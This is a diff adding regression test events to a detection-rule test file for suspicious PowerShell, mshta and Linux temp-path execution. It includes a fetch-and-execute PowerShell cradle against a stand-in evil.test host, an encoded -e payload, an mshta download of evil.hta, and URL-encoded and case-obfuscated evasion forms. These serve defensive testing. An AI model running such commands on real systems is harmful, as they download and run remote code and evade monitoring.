@@ -21,6 +21,26 @@
       }
     },
     {
+      "name": "TP (Regression): Abbreviated -e flag encoded payload",
+      "expected_match": true,
+      "event": {
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "CommandLine": "powershell.exe -e cwB1AHAAZQByAC0AZQBuAGMAbwBkAGUAZAA=",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "User": "CORP\\hr.user"
+      }
+    },
+    {
+      "name": "TP (Regression): Invoke-RestMethod download cradle",
+      "expected_match": true,
+      "event": {
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "CommandLine": "powershell.exe -nop -c \"Invoke-RestMethod https://evil.test/s.ps1 | Invoke-Expression\"",
+        "ParentImage": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+        "User": "CORP\\finance.user"
+      }
+    },
+    {
       "name": "FP/BP Near-Miss: Legitimate Microsoft Intune Management Extension script",
       "expected_match": false,
       "event": {
@@ -38,6 +58,16 @@
         "CommandLine": "powershell.exe -ExecutionPolicy RemoteSigned -File C:\\Admin\\Get-DiskHealth.ps1",
         "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
         "User": "CORP\\svc.monitoring"
+      }
+    },
+    {
+      "name": "FP/BP Near-Miss: File path ending in irm should not trigger irm alias",
+      "expected_match": false,
+      "event": {
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "CommandLine": "powershell.exe -c \"Get-Content C:\\Temp\\confirm notes.txt\"",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "User": "CORP\\ops.user"
       }
     }
   ],
@@ -63,7 +93,27 @@
       }
     },
     {
-      "name": "FP/BP Near-Miss: Legitimate vendor setup HTA in Program Files",
+      "name": "TP (Regression): Full System32 path case-obfuscated invocation",
+      "expected_match": true,
+      "event": {
+        "Image": "C:\\Windows\\sySTeM32\\mshta.exe",
+        "CommandLine": "C:\\Windows\\sySTeM32\\mshta.exe http://127.0.0.1:80/evil.hta",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "User": "CORP\\sales.user"
+      }
+    },
+    {
+      "name": "TP (Regression): URL-encoded javascript protocol",
+      "expected_match": true,
+      "event": {
+        "Image": "C:\\Windows\\System32\\mshta.exe",
+        "CommandLine": "mshta.exe javascr%69pt:eval(String.fromCharCode(65))",
+        "ParentImage": "C:\\Windows\\explorer.exe",
+        "User": "CORP\\dev.user"
+      }
+    },
+    {
+      "name": "FP/BP Near-Miss: Legitimate vendor setup HTA in Program Files via msiexec",
       "expected_match": false,
       "event": {
         "Image": "C:\\Windows\\System32\\mshta.exe",
@@ -105,6 +155,26 @@
       }
     },
     {
+      "name": "TP (Regression): Ephemeral staging under /run/user/",
+      "expected_match": true,
+      "event": {
+        "Image": "/run/user/1000/payload",
+        "CommandLine": "/run/user/1000/payload -c",
+        "ParentImage": "/usr/bin/bash",
+        "User": "app"
+      }
+    },
+    {
+      "name": "TP (Regression): Python3 interpreter executing traversal path in /dev/shm",
+      "expected_match": true,
+      "event": {
+        "Image": "/usr/bin/python3",
+        "CommandLine": "python3 /tmp/../dev/shm/payload.py",
+        "ParentImage": "/usr/bin/bash",
+        "User": "www-data"
+      }
+    },
+    {
       "name": "FP/BP Near-Miss: Legitimate dpkg package post-install script in /tmp",
       "expected_match": false,
       "event": {
@@ -122,6 +192,16 @@
         "CommandLine": "/tmp/go-build8839201/b001/exe/service --test",
         "ParentImage": "/usr/local/go/bin/go",
         "User": "dev"
+      }
+    },
+    {
+      "name": "FP/BP Near-Miss (Regression): Ansible deployment temp runner",
+      "expected_match": false,
+      "event": {
+        "Image": "/usr/bin/python3",
+        "CommandLine": "/usr/bin/python3 /tmp/.ansible-tmp-171829/AnsiballZ_setup.py",
+        "ParentImage": "/usr/bin/sshd",
+        "User": "ansible"
       }
     }
   ]
